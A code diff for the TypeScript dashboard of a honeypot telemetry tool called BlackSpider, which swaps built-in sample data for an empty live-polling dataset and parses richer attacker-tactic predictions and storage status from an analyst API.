-      predicted_tactic_name: item.predicted_tactic_name,
-      confidence: item.confidence,
-      likely_next_tactics: item.likely_next_tactics,
-      possible_techniques: item.possible_techniques,
-      session_progression: item.session_progression,
-    };
-    return {
-      ...item,
-      id: item.command_id ?? `${item.session_id}-${idx}`,
-      severity,
-      raw_jsonl: JSON.stringify(summaryRecord, null, 2),
-    };
-  }).sort((a, b) => b.command_ts.localeCompare(a.command_ts));
-
+export function createEmptyDataset(): TelemetryDataset {
   return {
-    source: "sample",
-    sourceLabel: "Built-in telemetry snapshot",
+    source: "live-idle",
+    sourceLabel: "Waiting for live agent_output/ stream",
     loadedAt: new Date().toISOString(),
-    hostLabel: "web-prod-01",
-    events,
-    sessions: buildSessions(events, undefined, SAMPLE_DETECTIONS, SAMPLE_NETWORK_ATTEMPTS),
-    authEvents: SAMPLE_AUTH_EVENTS,
-    networkAttempts: SAMPLE_NETWORK_ATTEMPTS,
-    detections: SAMPLE_DETECTIONS,
-    storageStatus: {
-      limit_policy: "rotate_and_prune",
-      any_limit_reached: false,
-      any_writes_halted: false,
-      agent_output: { total_bytes: 38420, budget_bytes: 268435456, usage_pct: 0.01 },
-      raw_honeypot: { total_bytes: 24110, budget_bytes: 134217728, usage_pct: 0.02 },
-    },
-    rawSyscallsCount: events.reduce((acc, ev) => acc + ev.syscalls.length, 0),
+    hostLabel: "research-vm-01",
+    events: [],
+    sessions: [],
+    authEvents: [],
+    networkAttempts: [],
+    detections: [],
+    rawSyscallsCount: 0,
     notes: [
-      "Populated from BlackSpider's schema v1 streams: auth_events.jsonl, clean_events.jsonl, command_telemetry.jsonl, clean_syscalls.jsonl, network_attempts.jsonl, detections.jsonl, and intent_output_log.jsonl.",
+      "Polling /api/telemetry for live BlackSpider streams (auth_events.jsonl, command_telemetry.jsonl, clean_syscalls.jsonl, network_attempts.jsonl, detections.jsonl, intent_output_log.jsonl).",
     ],
   };
 }
@@ -1782,6 +1033,55 @@ export function parseAnalystApiSnapshot(
       const confidence = hint ? asNumber(hint.confidence, topDet?.confidence ?? 0.5) : (topDet?.confidence ?? 0.5);
       const severity = topDet?.severity ?? inferSeverity(tacticId, confidence, cmd, Boolean(raw));
 
+      const hintProbsRaw =
+        hint?.all_tactic_probabilities && typeof hint.all_tactic_probabilities === "object"
+          ? (hint.all_tactic_probabilities as Record<string, unknown>)
+          : undefined;
+      const allProbs: Record<string, number> = {};
+      if (hintProbsRaw) {
+        for (const [k, v] of Object.entries(hintProbsRaw)) {
+          if (typeof v === "number" && Number.isFinite(v)) allProbs[k] = v;
+        }
+      }
+      if (Object.keys(allProbs).length === 0) {
+        allProbs[tacticId] = confidence;
+      }
+
+      const nextTactics: NextTactic[] = Array.isArray(hint?.likely_next_tactics)
+        ? hint.likely_next_tactics
+            .filter((item): item is Record<string, unknown> => Boolean(item && typeof item === "object"))
+            .map(item => ({
+              tactic_id: asString(item.tactic_id, "TA0007"),
+              probability: asNumber(item.probability, 0),
+            }))
+        : [];
+
+      const hintTechniques: TechniqueSummary[] = Array.isArray(hint?.possible_techniques)
+        ? hint.possible_techniques
+            .filter((item): item is Record<string, unknown> => Boolean(item && typeof item === "object"))
+            .map(item => ({
+              technique_id: asString(item.technique_id),
+              name: asString(item.name),
+              description: asString(item.description),
+            }))
+            .filter(t => t.technique_id.length > 0)
+        : [];
+
+      const techniques: TechniqueSummary[] =
+        hintTechniques.length > 0
+          ? hintTechniques
+          : topDet
+            ? topDet.technique_ids.map(tid => ({
+                technique_id: tid,
+                name: topDet.title,
+                description: topDet.confidence_rationale,
+              }))
+            : [];
+
+      const progression: string[] = Array.isArray(hint?.session_progression)
+        ? hint.session_progression.filter((t): t is string => typeof t === "string")
+        : [tacticId];
+
       const traceEntries = opts?.tracesByCommandId?.[cid] ?? [];
       const syscalls: SyscallLine[] = [];
       for (const entry of traceEntries) {
@@ -1813,17 +1113,15 @@ export function parseAnalystApiSnapshot(
         trace_bytes: asOptionalNumber(c.trace_bytes),
         trace_truncated: typeof c.trace_truncated === "boolean" ? c.trace_truncated : undefined,
         trace_ref: typeof c.trace_ref === "string" ? c.trace_ref : undefined,
-        previous_tactic: null,
+        previous_tactic: typeof hint?.previous_tactic === "string" ? hint.previous_tactic : null,
         predicted_tactic_id: tacticId,
         predicted_tactic_name: predictedName,
         confidence,
         severity,
-        likely_next_tactics: [],
-        possible_techniques: topDet
-          ? topDet.technique_ids.map(tid => ({ technique_id: tid, name: topDet.title, description: topDet.confidence_rationale }))
-          : [],
-        session_progression: [tacticId],
-        all_tactic_probabilities: { [tacticId]: confidence },
+        likely_next_tactics: nextTactics,
+        possible_techniques: techniques,
+        session_progression: progression,
+        all_tactic_probabilities: allProbs,
         syscalls,
         raw_jsonl: JSON.stringify(c, null, 2),
       };
@@ -1839,16 +1137,21 @@ export function parseAnalystApiSnapshot(
   }
 
   const label = asString(snap.dataset_label, "analyst-api");
+  const storageStatus =
+    snap.storage_status && typeof snap.storage_status === "object"
+      ? parseStorageStatus(JSON.stringify(snap.storage_status))
+      : undefined;
   return {
     source: opts?.source ?? "analyst-api",
     sourceLabel: opts?.sourceLabel ?? `BlackSpider Analyst API (${label})`,
     loadedAt: asString(snap.generated_at, new Date().toISOString()),
-    hostLabel: "web-prod-01",
+    hostLabel: "blackspider-sensor",
     events,
     sessions: buildSessions(events, activeIds, detections, networkAttempts),
     authEvents,
     networkAttempts,
     detections,
+    storageStatus,
     rawSyscallsCount: totalTraceLines,
     notes: [
       `Loaded schema v${asNumber(snap.schema_version, 1)} snapshot (${detections.length} detections, ${events.length} commands, ${networkAttempts.length} network attempts).`,
